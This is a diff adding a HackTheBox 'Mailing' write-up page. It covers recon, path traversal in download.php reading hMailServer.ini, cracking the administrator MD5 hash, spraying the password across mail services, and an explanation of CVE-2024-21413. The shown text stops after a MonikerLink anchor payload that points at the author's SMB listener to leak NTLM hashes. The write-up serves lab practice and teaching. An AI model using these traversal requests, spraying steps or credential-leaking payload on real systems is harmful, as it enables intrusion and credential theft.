@@ -1,0 +1,1052 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <link rel="canonical" href="https://ribeir.in/writeups/htb/mailing.html" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <link rel="icon" href="/favicon.ico" sizes="any">
+    <link rel="apple-touch-icon" href="/images/gaules_anao.jpeg">
+    <title>[HTB] Mailing - ribeir.in</title>
+    <link rel="stylesheet" href="../../css/style.css">
+</head>
+<body>
+    <div class="container">
+        <div data-component="header" data-base-path="../../"></div>
+
+        <main>
+            <article class="content">
+                <a class="back-link" href="../hackthebox.html">← hackthebox</a>
+
+                <div class="article-head">
+                    <span class="badge badge-htb">HTB</span>
+                    <span class="diff diff-easy">easy</span>
+                    <span class="article-cat">· windows / web</span>
+                </div>
+
+                <h1>Mailing</h1>
+
+                <div class="info-grid">
+                    <div class="info-cell"><span class="info-label">platform</span><span class="info-val">HackTheBox</span></div>
+                    <div class="info-cell"><span class="info-label">machine</span><span class="info-val">Mailing</span></div>
+                    <div class="info-cell"><span class="info-label">category</span><span class="info-val">Web</span></div>
+                    <div class="info-cell"><span class="info-label">os</span><span class="info-val">Windows</span></div>
+                </div>
+
+                <div class="tags">
+                    <span class="tag">path traversal file read in download.php</span>
+                    <span class="tag">hmailserver.ini md5 administrator hash</span>
+                    <span class="tag">mailbox credential reuse (administrator@mailing.htb)</span>
+                    <span class="tag">cve-2024-21413 monikerlink ntlm leak</span>
+                    <span class="tag">netntlmv2 crack + winrm</span>
+                    <span class="tag">cve-2023-2255 libreoffice malicious .odt</span>
+                    <span class="tag">scheduled task opening documents as localadmin</span>
+                </div>
+
+                <img src="../../images/hackthebox/mailing/mailing.png" alt="Mailing Machine" style="max-width: 100%; margin-bottom: 20px;">
+
+
+                <h2>Recon</h2>
+
+                <p>Starting with <code>nmap</code>. The box is a Windows host running a full <strong>hMailServer</strong> stack (SMTP on 25/465/587, POP3 on 110, IMAP on 143/993), IIS on 80, SMB on 445 and WinRM on 5985. HTTP redirects to <strong>mailing.htb</strong>, so that name goes into <code>/etc/hosts</code>.</p>
+
+                <pre><code># Nmap 7.98 scan initiated Wed Dec  2 11:05:00 2026 as: nmap -Pn -v -T5 --min-rate 2000 -oN nmap -sSVC -p- 10.129.109.254
+Nmap scan report for 10.129.109.254
+Host is up (0.15s latency).
+Not shown: 65515 filtered tcp ports (no-response)
+PORT      STATE SERVICE       VERSION
+25/tcp    open  smtp          hMailServer smtpd
+| smtp-commands: mailing.htb, SIZE 20480000, AUTH LOGIN PLAIN, HELP
+|_ 211 DATA HELO EHLO MAIL NOOP QUIT RCPT RSET SAML TURN VRFY
+80/tcp    open  http          Microsoft IIS httpd 10.0
+|_http-server-header: Microsoft-IIS/10.0
+|_http-title: Did not follow redirect to http://mailing.htb
+| http-methods:
+|_  Supported Methods: GET HEAD POST OPTIONS
+110/tcp   open  pop3          hMailServer pop3d
+|_pop3-capabilities: TOP USER UIDL
+135/tcp   open  msrpc         Microsoft Windows RPC
+139/tcp   open  netbios-ssn   Microsoft Windows netbios-ssn
+143/tcp   open  imap          hMailServer imapd
+|_imap-capabilities: CAPABILITY SORT CHILDREN IMAP4 IMAP4rev1 completed NAMESPACE RIGHTS=texkA0001 ACL OK QUOTA IDLE
+445/tcp   open  microsoft-ds?
+465/tcp   open  ssl/smtp      hMailServer smtpd
+| smtp-commands: mailing.htb, SIZE 20480000, AUTH LOGIN PLAIN, HELP
+|_ 211 DATA HELO EHLO MAIL NOOP QUIT RCPT RSET SAML TURN VRFY
+| ssl-cert: Subject: commonName=mailing.htb/organizationName=Mailing Ltd/stateOrProvinceName=EU\Spain/countryName=EU
+| Issuer: commonName=mailing.htb/organizationName=Mailing Ltd/stateOrProvinceName=EU\Spain/countryName=EU
+| Public Key type: rsa
+| Public Key bits: 2048
+| Signature Algorithm: sha256WithRSAEncryption
+| Not valid before: 2024-02-27T18:24:10
+| Not valid after:  2029-10-06T18:24:10
+| MD5:     bd32 df3f 1d16 08b8 99d2 e39b 6467 297e
+| SHA-1:   5c3e 5265 c5bc 68ab aaac 0d8f ab8d 90b4 7895 a3d7
+|_SHA-256: 8d7d 9d08 9308 16c7 b0ff 8cf5 6dea 95a4 46df 683a 8516 9ae0 8269 7677 f80b 5b1e
+|_ssl-date: TLS randomness does not represent time
+587/tcp   open  smtp          hMailServer smtpd
+|_ssl-date: TLS randomness does not represent time
+| smtp-commands: mailing.htb, SIZE 20480000, STARTTLS, AUTH LOGIN PLAIN, HELP
+|_ 211 DATA HELO EHLO MAIL NOOP QUIT RCPT RSET SAML TURN VRFY
+| ssl-cert: Subject: commonName=mailing.htb/organizationName=Mailing Ltd/stateOrProvinceName=EU\Spain/countryName=EU
+| Issuer: commonName=mailing.htb/organizationName=Mailing Ltd/stateOrProvinceName=EU\Spain/countryName=EU
+| Public Key type: rsa
+| Public Key bits: 2048
+| Signature Algorithm: sha256WithRSAEncryption
+| Not valid before: 2024-02-27T18:24:10
+| Not valid after:  2029-10-06T18:24:10
+| MD5:     bd32 df3f 1d16 08b8 99d2 e39b 6467 297e
+| SHA-1:   5c3e 5265 c5bc 68ab aaac 0d8f ab8d 90b4 7895 a3d7
+|_SHA-256: 8d7d 9d08 9308 16c7 b0ff 8cf5 6dea 95a4 46df 683a 8516 9ae0 8269 7677 f80b 5b1e
+993/tcp   open  ssl/imap      hMailServer imapd
+|_imap-capabilities: CAPABILITY SORT CHILDREN IMAP4 IMAP4rev1 completed NAMESPACE RIGHTS=texkA0001 ACL OK QUOTA IDLE
+| ssl-cert: Subject: commonName=mailing.htb/organizationName=Mailing Ltd/stateOrProvinceName=EU\Spain/countryName=EU
+| Issuer: commonName=mailing.htb/organizationName=Mailing Ltd/stateOrProvinceName=EU\Spain/countryName=EU
+| Public Key type: rsa
+| Public Key bits: 2048
+| Signature Algorithm: sha256WithRSAEncryption
+| Not valid before: 2024-02-27T18:24:10
+| Not valid after:  2029-10-06T18:24:10
+| MD5:     bd32 df3f 1d16 08b8 99d2 e39b 6467 297e
+| SHA-1:   5c3e 5265 c5bc 68ab aaac 0d8f ab8d 90b4 7895 a3d7
+|_SHA-256: 8d7d 9d08 9308 16c7 b0ff 8cf5 6dea 95a4 46df 683a 8516 9ae0 8269 7677 f80b 5b1e
+|_ssl-date: TLS randomness does not represent time
+5040/tcp  open  unknown
+5985/tcp  open  http          Microsoft HTTPAPI httpd 2.0 (SSDP/UPnP)
+|_http-server-header: Microsoft-HTTPAPI/2.0
+|_http-title: Not Found
+7680/tcp  open  pando-pub?
+47001/tcp open  http          Microsoft HTTPAPI httpd 2.0 (SSDP/UPnP)
+|_http-title: Not Found
+|_http-server-header: Microsoft-HTTPAPI/2.0
+49664/tcp open  msrpc         Microsoft Windows RPC
+49665/tcp open  msrpc         Microsoft Windows RPC
+49666/tcp open  msrpc         Microsoft Windows RPC
+49667/tcp open  msrpc         Microsoft Windows RPC
+49668/tcp open  msrpc         Microsoft Windows RPC
+63788/tcp open  msrpc         Microsoft Windows RPC
+Service Info: Host: mailing.htb; OS: Windows; CPE: cpe:/o:microsoft:windows
+
+Host script results:
+| smb2-time:
+|   date: 2026-12-02T14:09:22
+|_  start_date: N/A
+| smb2-security-mode:
+|   3.1.1:
+|_    Message signing enabled but not required
+
+Read data files from: /usr/bin/../share/nmap
+Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+# Nmap done at Wed Dec  2 11:10:12 2026 -- 1 IP address (1 host up) scanned in 312.24 seconds</code></pre>
+
+                <p>Poking SMTP by hand gives nothing useful: <code>VRFY</code> is disallowed and NTLM auth is not offered, only <code>AUTH LOGIN PLAIN</code>. The TLS certificate does leak one address, <strong>ruy@mailing.htb</strong>.</p>
+
+                <pre><code>[Mailing] openssl s_client -starttls smtp -crlf -connect mailing.htb:587
+Connecting to 10.129.109.254
+CONNECTED(00000003)
+depth=0 C=EU, ST=EU\\Spain, L=Madrid, O=Mailing Ltd, OU=MAILING, CN=mailing.htb, emailAddress=ruy@mailing.htb
+verify error:num=18:self-signed certificate
+verify return:1
+depth=0 C=EU, ST=EU\\Spain, L=Madrid, O=Mailing Ltd, OU=MAILING, CN=mailing.htb, emailAddress=ruy@mailing.htb
+verify return:1
+---
+Certificate chain
+ 0 s:C=EU, ST=EU\\Spain, L=Madrid, O=Mailing Ltd, OU=MAILING, CN=mailing.htb, emailAddress=ruy@mailing.htb
+   i:C=EU, ST=EU\\Spain, L=Madrid, O=Mailing Ltd, OU=MAILING, CN=mailing.htb, emailAddress=ruy@mailing.htb
+   a:PKEY: RSA, 2048 (bit); sigalg: sha256WithRSAEncryption
+   v:NotBefore: Feb 27 18:24:10 2024 GMT; NotAfter: Oct  6 18:24:10 2029 GMT
+---
+Server certificate
+-----BEGIN CERTIFICATE-----
+MIIDpzCCAo8CFAOEgqHfMCTRuxKnlGO4GzOrSlUBMA0GCSqGSIb3DQEBCwUAMIGP
+MQswCQYDVQQGEwJFVTERMA8GA1UECAwIRVVcU3BhaW4xDzANBgNVBAcMBk1hZHJp
+ZDEUMBIGA1UECgwLTWFpbGluZyBMdGQxEDAOBgNVBAsMB01BSUxJTkcxFDASBgNV
+BAMMC21haWxpbmcuaHRiMR4wHAYJKoZIhvcNAQkBFg9ydXlAbWFpbGluZy5odGIw
+HhcNMjQwMjI3MTgyNDEwWhcNMjkxMDA2MTgyNDEwWjCBjzELMAkGA1UEBhMCRVUx
+ETAPBgNVBAgMCEVVXFNwYWluMQ8wDQYDVQQHDAZNYWRyaWQxFDASBgNVBAoMC01h
+aWxpbmcgTHRkMRAwDgYDVQQLDAdNQUlMSU5HMRQwEgYDVQQDDAttYWlsaW5nLmh0
+YjEeMBwGCSqGSIb3DQEJARYPcnV5QG1haWxpbmcuaHRiMIIBIjANBgkqhkiG9w0B
+AQEFAAOCAQ8AMIIBCgKCAQEAqp4+GH5rHUD+6aWIgePufgFDz+P7Ph8l8lglXk4E
+wO5lTt/9FkIQykSUwn1zrvIyX2lk6IPN+airnp9irb7Y3mTcGPerX6xm+a9HKv/f
+i3xF2oo3Km6EddnUySRuvj8srEu/2REe/Ip2cIj85PGDOEYsp1MmjM8ser+VQC8i
+ESvrqWBR2B5gtkoGhdVIlzgbuAsPyriHYjNQ7T+ONta3oGOHFUqRIcIZ8GQqUJlG
+pyERkp8reJe2a1u1Gl/aOKZoU0yvttYEY1TSu4l55al468YAMTvR3cCEvKKx9SK4
+OHC8uYfnQAITdP76Kt/FO7CMqWWVuPGcAEiYxK4BcK7U0wIDAQABMA0GCSqGSIb3
+DQEBCwUAA4IBAQCCKIh0MkcgsDtZ1SyFZY02nCtsrcmEIF8++w65WF1fW0H4t9VY
+yJpB1OEiU+ErYQnR2SWlsZSpAqgchJhBVMY6cqGpOC1D4QHPdn0BUOiiD50jkDIx
+Qgsu0BFYnMB/9iA64nsuxdTGpFcDJRfKVHlGgb7p1nn51kdqSlnR+YvHvdjH045g
+ZQ3JHR8iU4thF/t6pYlOcVMs5WCUhKKM4jyucvZ/C9ug9hg3YsEWxlDwyLHmT/4R
+8wvyaiezGnQJ8Mf52qSmSP0tHxj2pdoDaJfkBsaNiT+AKCcY6KVAocmqnZDWQWut
+spvR6dxGnhAPqngRD4sTLBWxyTTR/brJeS/k
+-----END CERTIFICATE-----
+subject=C=EU, ST=EU\\Spain, L=Madrid, O=Mailing Ltd, OU=MAILING, CN=mailing.htb, emailAddress=ruy@mailing.htb
+issuer=C=EU, ST=EU\\Spain, L=Madrid, O=Mailing Ltd, OU=MAILING, CN=mailing.htb, emailAddress=ruy@mailing.htb
+---
+No client certificate CA names sent
+Peer signing digest: SHA256
+Peer signature type: rsa_pss_rsae_sha256
+Peer Temp Key: ECDH, prime256v1, 256 bits
+---
+SSL handshake has read 1726 bytes and written 1712 bytes
+Verification error: self-signed certificate
+---
+New, TLSv1.2, Cipher is ECDHE-RSA-AES256-GCM-SHA384
+Protocol: TLSv1.2
+Server public key is 2048 bit
+Secure Renegotiation IS supported
+Compression: NONE
+Expansion: NONE
+No ALPN negotiated
+SSL-Session:
+    Protocol  : TLSv1.2
+    Cipher    : ECDHE-RSA-AES256-GCM-SHA384
+    Session-ID: 3E94E70A7AB9B1C37DC5F4F283D147DFF4DCC2C10876E22D11E38A81BA593729
+    Session-ID-ctx:
+    Master-Key: 911715E4E125EA9A0261D3D231CF12551EA77781BC9DFB2F04F44F3ABF37B630983D8234774BDB90CE648DD64A9B06E5
+    PSK identity: None
+    PSK identity hint: None
+    SRP username: None
+    TLS session ticket lifetime hint: 7200 (seconds)
+    TLS session ticket:
+    0000 - 6f 76 05 eb b2 ee 80 da-4f 30 64 7d de 06 c3 0c   ov......O0d}....
+    0010 - 90 93 7d 46 36 46 7b 6c-75 b8 19 18 16 26 43 b9   ..}F6F{lu....&amp;C.
+    0020 - c4 ba 2a 6a 12 d8 ed 37-70 8f 56 65 76 d1 b2 6f   ..*j...7p.Vev..o
+    0030 - 05 3b ff f5 07 31 ca 8e-7c 64 dd ea 0d 43 4b 4f   .;...1..|d...CKO
+    0040 - 8d 9e e1 6c eb 01 0d 65-79 3b e3 f6 f5 18 9d d6   ...l...ey;......
+    0050 - 15 ad ef e5 d9 f0 63 7e-b3 50 64 dd 8c c5 f3 f0   ......c~.Pd.....
+    0060 - 00 47 51 f2 46 62 42 fc-2d 54 e9 b9 62 d8 c5 53   .GQ.FbB.-T..b..S
+    0070 - 43 da 47 23 67 d6 67 68-40 91 27 4a 5c 3a 8b 80   C.G#g.gh@.'J\:..
+    0080 - d4 9c cd 45 38 40 8a 02-04 74 77 f5 3e 45 92 bf   ...E8@...tw.&gt;E..
+    0090 - 08 99 0e f3 46 4f 0d 62-50 db 52 dc bd 24 ed e7   ....FO.bP.R..$..
+
+    Start Time: 1796226532
+    Timeout   : 7200 (sec)
+    Verify return code: 18 (self-signed certificate)
+    Extended master secret: yes
+---
+250 HELP
+HELO
+501 HELO Invalid domain address.
+HELO mailing.htb
+250 Hello.
+AUTH NTLM 334
+504 Authentication mechanism not supported.
+EHLO all
+250-mailing.htb
+250-SIZE 20480000
+250-AUTH LOGIN PLAIN
+250 HELP
+VRFY root
+502 VRFY disallowed.</code></pre>
+
+                <p>The website is the landing page for the hMailServer install. It mentions a possible <strong>john</strong> on the team and offers a download link for the setup guide at <code>/download.php?file=instructions.pdf</code>. The PDF walks a user through configuring <strong>Windows Mail</strong> against the server, using a placeholder <code>user@mailing.htb</code> / <code>password</code> account in the screenshots and showing <strong>maya@mailing.htb</strong>. The placeholder credentials do not work anywhere (SMB returns <code>STATUS_LOGON_FAILURE</code>, IMAP rejects them), but the Windows Mail detail matters later.</p>
+
+                <h2>Path traversal in download.php</h2>
+
+                <p>A <code>file</code> parameter that serves files straight from disk is the obvious thing to test. An absolute path fails with <em>"File not found."</em>, which tells me the script prepends its own base directory to my input:</p>
+
+                <pre><code>GET /download.php?file=C:\Windows\win.ini
+
+HTTP/1.1 200 OK
+Content-Type: text/html; charset=UTF-8
+Server: Microsoft-IIS/10.0
+X-Powered-By: PHP/8.3.3
+X-Powered-By: ASP.NET
+Date: Wed, 02 Dec 2026 14:35:45 GMT
+Content-Length: 15
+
+File not found.</code></pre>
+
+                <p>Relative traversal out of that base directory works fine:</p>
+
+                <pre><code>GET /download.php?file=..\..\..\..\..\..\..\..\Windows\System32\drivers\etc\hosts
+
+HTTP/1.1 200 OK
+Cache-Control: must-revalidate
+Pragma: public
+Content-Type: application/octet-stream
+Expires: 0
+Server: Microsoft-IIS/10.0
+X-Powered-By: PHP/8.3.3
+Content-Description: File Transfer
+Content-Disposition: attachment; filename="hosts"
+X-Powered-By: ASP.NET
+Date: Wed, 02 Dec 2026 14:37:07 GMT
+Content-Length: 849
+
+# Copyright (c) 1993-2009 Microsoft Corp.
+#
+# This is a sample HOSTS file used by Microsoft TCP/IP for Windows.
+#
+# This file contains the mappings of IP addresses to host names. Each
+# entry should be kept on an individual line. The IP address should
+# be placed in the first column followed by the corresponding host name.
+# The IP address and the host name should be separated by at least one
+# space.
+#
+# Additionally, comments (such as these) may be inserted on individual
+# lines or following the machine name denoted by a '#' symbol.
+#
+# For example:
+#
+#      102.54.94.97     rhino.acme.com          # source server
+#       38.25.63.10     x.acme.com              # x client host
+
+# localhost name resolution is handled within DNS itself.
+#	127.0.0.1       localhost
+#	::1             localhost
+
+127.0.0.1	mailing.htb</code></pre>
+
+                <p>Because the start of the path is fixed by the script, I cannot turn this into a UNC path (<code>\\10.10.14.241\share\x</code>) to make the server authenticate to my SMB listener, and that attempt indeed produced nothing. So it stays a pure file read, and the most valuable file on a mail server is its configuration. Following the <a href="https://www.hmailserver.com/documentation/latest/reference_inifilesettings/">hMailServer INI reference</a>, the config lives at <code>Bin\hMailServer.ini</code> under the install folder:</p>
+
+                <pre><code>GET /download.php?file=..\..\..\..\..\..\..\..\Program+Files+(x86)\hMailServer\Bin\hMailServer.ini
+
+[Directories]
+ProgramFolder=C:\Program Files (x86)\hMailServer
+DatabaseFolder=C:\Program Files (x86)\hMailServer\Database
+DataFolder=C:\Program Files (x86)\hMailServer\Data
+LogFolder=C:\Program Files (x86)\hMailServer\Logs
+TempFolder=C:\Program Files (x86)\hMailServer\Temp
+EventFolder=C:\Program Files (x86)\hMailServer\Events
+[GUILanguages]
+ValidLanguages=english,swedish
+[Security]
+AdministratorPassword=841bb5acfa6779ae432fd7a4e6600ba7
+[Database]
+Type=MSSQLCE
+Username=
+Password=0a9f8ad8bf896b501dde74f08efd7e4c
+PasswordEncryption=1
+Port=0
+Server=
+Database=hMailServer
+Internal=1</code></pre>
+
+                <p>hMailServer stores the administrator password as a plain, unsalted MD5, so it falls to rockyou in a second. The database <code>Password</code> is a different story: <code>PasswordEncryption=1</code> means it is encrypted, not hashed, which is why cracking it as MD5 returned nothing.</p>
+
+                <pre><code>[Mailing] hashcat --identify hash
+The following 12 hash-modes match the structure of your input hash:
+
+      # | Name                                                       | Category
+  ======+============================================================+======================================
+    900 | MD4                                                        | Raw Hash
+      0 | MD5                                                        | Raw Hash
+     70 | md5(utf16le($pass))                                        | Raw Hash
+   2600 | md5(md5($pass))                                            | Raw Hash salted and/or iterated
+   3500 | md5(md5(md5($pass)))                                       | Raw Hash salted and/or iterated
+   4400 | md5(sha1($pass))                                           | Raw Hash salted and/or iterated
+  20900 | md5(sha1($pass).md5($pass).sha1($pass))                    | Raw Hash salted and/or iterated
+  32800 | md5(sha1(md5($pass)))                                      | Raw Hash salted and/or iterated
+   4300 | md5(strtoupper(md5($pass)))                                | Raw Hash salted and/or iterated
+   1000 | NTLM                                                       | Operating System
+   9900 | Radmin2                                                    | Operating System
+   8600 | Lotus Notes/Domino 5                                       | Enterprise Application Software (EAS)
+
+[Mailing] hashcat -m 0 hash /usr/share/wordlists/rockyou.txt
+hashcat (v7.1.2-382-g2d71af371) starting
+
+OpenCL API (OpenCL 3.0 PoCL 6.0+debian  Linux, None+Asserts, RELOC, SPIR-V, LLVM 18.1.8, SLEEF, DISTRO, POCL_DEBUG) - Platform #1 [The pocl project]
+====================================================================================================================================================
+* Device #01: cpu-haswell-12th Gen Intel(R) Core(TM) i5-12450H, 6565/13130 MB (2048 MB allocatable), 12MCU
+
+Minimum password length supported by kernel: 0
+Maximum password length supported by kernel: 256
+
+Hashes: 1 digests; 1 unique digests, 1 unique salts
+Bitmaps: 16 bits, 65536 entries, 0x0000ffff mask, 262144 bytes, 5/13 rotates
+Rules: 1
+
+Optimizers applied:
+* Zero-Byte
+* Early-Skip
+* Not-Salted
+* Not-Iterated
+* Single-Hash
+* Single-Salt
+* Raw-Hash
+
+ATTENTION! Pure (unoptimized) backend kernels selected.
+Pure kernels can crack longer passwords, but drastically reduce performance.
+If you want to switch to optimized kernels, append -O to your commandline.
+See the above message to find out about the exact limits.
+
+Watchdog: Temperature abort trigger set to 90c
+
+Host memory allocated for this attack: 515 MB (2047 MB free)
+
+Dictionary cache hit:
+* Filename..: /usr/share/wordlists/rockyou.txt
+* Passwords.: 14344384
+* Bytes.....: 139921497
+* Keyspace..: 14344384
+
+841bb5acfa6779ae432fd7a4e6600ba7:homenetworkingadministrator
+
+Session..........: hashcat
+Status...........: Cracked
+Hash.Mode........: 0 (MD5)
+Hash.Target......: 841bb5acfa6779ae432fd7a4e6600ba7
+Time.Started.....: Wed Dec  2 11:55:31 2026 (1 sec)
+Time.Estimated...: Wed Dec  2 11:55:32 2026 (0 secs)
+Kernel.Feature...: Pure Kernel (password length 0-256 bytes)
+Guess.Base.......: File (/usr/share/wordlists/rockyou.txt)
+Guess.Queue......: 1/1 (100.00%)
+Speed.#01........: 12285.5 kH/s (0.18ms) @ Accel:1024 Loops:1 Thr:1 Vec:8
+Recovered........: 1/1 (100.00%) Digests (total), 1/1 (100.00%) Digests (new)
+Progress.........: 7569408/14344384 (52.77%)
+Rejected.........: 0/7569408 (0.00%)
+Restore.Point....: 7557120/14344384 (52.68%)
+Restore.Sub.#01..: Salt:0 Amplifier:0-1 Iteration:0-1
+Candidate.Engine.: Device Generator
+Candidates.#01...: honey@6093 -&gt; holeycow
+Hardware.Mon.#01.: Temp: 86c Util: 24%
+
+Started: Wed Dec  2 11:55:30 2026
+Stopped: Wed Dec  2 11:55:33 2026</code></pre>
+
+                <h2>Finding where the password works</h2>
+
+                <p><code>homenetworkingadministrator</code> does not work over SMB for <code>ruy</code>, <code>maya</code> or <code>john</code>, with or without the <code>@mailing.htb</code> suffix:</p>
+
+                <pre><code>[Mailing] nxc smb mailing.htb -u 'ruy' -p 'homenetworkingadministrator' --shares
+SMB         10.129.109.254  445    MAILING          [*] Windows 10 / Server 2019 Build 19041 x64 (name:MAILING) (domain:MAILING) (signing:False) (SMBv1:False)
+SMB         10.129.109.254  445    MAILING          [-] MAILING\ruy:homenetworkingadministrator STATUS_LOGON_FAILURE
+
+[Mailing] nxc smb mailing.htb -u 'maya' -p 'homenetworkingadministrator' --shares
+SMB         10.129.109.254  445    MAILING          [*] Windows 10 / Server 2019 Build 19041 x64 (name:MAILING) (domain:MAILING) (signing:False) (SMBv1:False)
+SMB         10.129.109.254  445    MAILING          [-] MAILING\maya:homenetworkingadministrator STATUS_LOGON_FAILURE
+
+[Mailing] nxc smb mailing.htb -u 'john' -p 'homenetworkingadministrator' --shares
+SMB         10.129.109.254  445    MAILING          [*] Windows 10 / Server 2019 Build 19041 x64 (name:MAILING) (domain:MAILING) (signing:False) (SMBv1:False)
+SMB         10.129.109.254  445    MAILING          [-] MAILING\john:homenetworkingadministrator STATUS_LOGON_FAILURE
+
+[Mailing] nxc smb mailing.htb -u 'ruy@mailing.htb' -p 'homenetworkingadministrator' --shares
+SMB         10.129.109.254  445    MAILING          [*] Windows 10 / Server 2019 Build 19041 x64 (name:MAILING) (domain:MAILING) (signing:False) (SMBv1:False)
+SMB         10.129.109.254  445    MAILING          [-] MAILING\ruy@mailing.htb:homenetworkingadministrator STATUS_LOGON_FAILURE
+
+[Mailing] nxc smb mailing.htb -u 'maya@mailing.htb' -p 'homenetworkingadministrator' --shares
+SMB         10.129.109.254  445    MAILING          [*] Windows 10 / Server 2019 Build 19041 x64 (name:MAILING) (domain:MAILING) (signing:False) (SMBv1:False)
+SMB         10.129.109.254  445    MAILING          [-] MAILING\maya@mailing.htb:homenetworkingadministrator STATUS_LOGON_FAILURE
+
+[Mailing] nxc smb mailing.htb -u 'john@mailing.htb' -p 'homenetworkingadministrator' --shares
+SMB         10.129.109.254  445    MAILING          [*] Windows 10 / Server 2019 Build 19041 x64 (name:MAILING) (domain:MAILING) (signing:False) (SMBv1:False)
+SMB         10.129.109.254  445    MAILING          [-] MAILING\john@mailing.htb:homenetworkingadministrator STATUS_LOGON_FAILURE</code></pre>
+
+                <p>The mail services are more helpful, because hMailServer answers a short username with <em>"Please use full email address as user name"</em>. Spraying full addresses over POP3, the one that opens is the hMailServer administrator's own mailbox:</p>
+
+                <pre><code>[Mailing] telnet mailing.htb 110
+Trying 10.129.109.254...
+Connected to mailing.htb.
+Escape character is '^]'.
++OK POP3
+USER ruy
++OK Send your password
+PASS homenetworkingadministrator
+-ERR Invalid user name or password. Please use full email address as user name.
+user maya
++OK Send your password
+homenetworkingadministrator
+-ERR Invalid command in current state.
+pass homenetworkingadministrator
+-ERR Invalid user name or password. Please use full email address as user name.
+user john
++OK Send your password
+pass homenetworkingadministrator
+-ERR Invalid user name or password. Please use full email address as user name.
+user ruy@mailing.htb
++OK Send your password
+pass homenetworkingadministrator
+-ERR Invalid user name or password.
+user maya@mailing.htb
++OK Send your password
+pass homenetworkingadministrator
+-ERR Invalid user name or password.
+user john@mailing.htb
++OK Send your password
+pass homenetworkingadministrator
+-ERR Invalid user name or password.
+user administrator
++OK Send your password
+homenetworkingadministrator
+-ERR Invalid command in current state.
+pass homenetworkingadministrator
+-ERR Invalid user name or password. Please use full email address as user name.
+user administrator@mailing.htb
++OK Send your password
+pass homenetworkingadministrator
++OK Mailbox locked and ready</code></pre>
+
+                <p>The same credentials log in over IMAP, but the inbox is empty:</p>
+
+                <pre><code>[Mailing] telnet mailing.htb 143
+Trying 10.129.109.254...
+Connected to mailing.htb.
+Escape character is '^]'.
+* OK IMAPrev1
+A1 LOGIN administrator homenetworkingadministrator
+A1 NO Invalid user name or password. Please use full email address as user name.
+A1 LOGIN administrator@mailing.htb homenetworkingadministrator
+A1 OK LOGIN completed
+A1 LIST "" *
+* LIST (\HasNoChildren) "." "INBOX"
+A1 OK LIST completed
+A1 LIST INBOX *
+* LIST (\HasNoChildren) "." "INBOX"
+A1 OK LIST completed
+ A1 LSUB "" *
+A1 LSUB "" * BAD NULL COMMAND
+
+ BAD NULL COMMAND
+A1 STATUS INBOX
+* STATUS "INBOX" ()
+A1 OK Status completed
+A1 SELECT INBOX
+* 0 EXISTS
+* 0 RECENT
+* FLAGS (\Deleted \Seen \Draft \Answered \Flagged)
+* OK [UIDVALIDITY 1709316818] current uidvalidity
+* OK [UIDNEXT 1] next uid
+* OK [PERMANENTFLAGS (\Deleted \Seen \Draft \Answered \Flagged)] limited
+A1 OK [READ-WRITE] SELECT completed</code></pre>
+
+                <p>What really matters is that an authenticated account lets me send mail through the server to any local user:</p>
+
+                <pre><code>[Mailing] swaks --server mailing.htb --port 25 --auth LOGIN --auth-user administrator@mailing.htb --auth-password 'homenetworkingadministrator' --from administrator@mailing.htb --to administrator@mailing.htb --header "Subject: teste" --body "funcionou?"
+=== Trying mailing.htb:25...
+=== Connected to mailing.htb.
+&lt;-  220 mailing.htb ESMTP
+ -&gt; EHLO ubuntu
+&lt;-  250-mailing.htb
+&lt;-  250-SIZE 20480000
+&lt;-  250-AUTH LOGIN PLAIN
+&lt;-  250 HELP
+ -&gt; AUTH LOGIN
+&lt;-  334 VXNlcm5hbWU6
+ -&gt; YWRtaW5pc3RyYXRvckBtYWlsaW5nLmh0Yg==
+&lt;-  334 UGFzc3dvcmQ6
+ -&gt; aG9tZW5ldHdvcmtpbmdhZG1pbmlzdHJhdG9y
+&lt;-  235 authenticated.
+ -&gt; MAIL FROM:&lt;administrator@mailing.htb&gt;
+&lt;-  250 OK
+ -&gt; RCPT TO:&lt;administrator@mailing.htb&gt;
+&lt;-  250 OK
+ -&gt; DATA
+&lt;-  354 OK, send.
+ -&gt; Date: Wed, 02 Dec 2026 14:19:33 -0300
+ -&gt; To: administrator@mailing.htb
+ -&gt; From: administrator@mailing.htb
+ -&gt; Subject: teste
+ -&gt; Message-Id: &lt;20261202141933.183730@ubuntu&gt;
+ -&gt; X-Mailer: swaks v20240103.0 jetmore.org/john/code/swaks/
+ -&gt;
+ -&gt; funcionou?
+ -&gt;
+ -&gt;
+ -&gt; .
+&lt;-  250 Queued (1.157 seconds)
+ -&gt; QUIT
+&lt;-  221 goodbye
+=== Connection closed with remote host.</code></pre>
+
+                <h2>Exploitation</h2>
+
+                <h3>Picking the client-side bug</h3>
+
+                <p>With nothing else on the server side, the remaining target is the user reading mail. The PDF says the staff use Windows Mail, and searching for Windows Mail and Outlook bugs from 2024 (the year the box was released) turns up two candidates. <strong>CVE-2024-21378</strong> (the NetSPI forms bug) is out: it plants a malicious form in the victim's mailbox over MAPI/EWS, which needs Exchange and the victim's own credentials, and hMailServer only speaks SMTP, IMAP and POP3. The other one, <strong>CVE-2024-21413</strong> ("MonikerLink"), only needs the victim to click a link in an email, and I can already send email.</p>
+
+                <h3>CVE-2024-21413 (MonikerLink)</h3>
+
+                <p>Following <a href="https://research.checkpoint.com/2024/the-risks-of-the-monikerlink-bug-in-microsoft-outlook-and-the-big-picture/">Check Point's write-up</a>: Outlook normally refuses to open a <code>file://</code> hyperlink pointing at a remote share and shows a security warning instead. Check Point found that appending an exclamation mark and any text to the path (<code>file:///\\host\share\test.rtf!something</code>) skips that check. The string is no longer treated as a plain file path; Outlook hands it to the Windows COM API (<code>MkParseDisplayName</code> in <code>ole32.dll</code>), which parses the <code>!</code> as a composite moniker: a file moniker for <code>\\host\share\test.rtf</code> plus an item moniker for <code>something</code>. Resolving the file moniker makes Windows open the remote path over SMB, and Windows authenticates to that SMB server automatically with the logged-in user's NTLM credentials. If the file is an Office document, the COM server (Word) opens it outside Protected View, which is where the RCE half of the CVE comes from. Here I only need the first half, the leaked NetNTLMv2 response.</p>
+
+                <img src="../../images/hackthebox/mailing/CVE-2024-21413_works.png" alt="CVE-2024-21413 MonikerLink attack chain" style="max-width: 100%; margin: 20px 0;">
+
+                <p>I start an Impacket SMB server to catch the authentication, then send the link to every address I know. The payload is just an anchor:</p>
+
+                <pre><code>*&lt;a href="file:///\\10.10.14.241\share\test.rtf!something"&gt;CLICK ME&lt;/a&gt;*</code></pre>
+
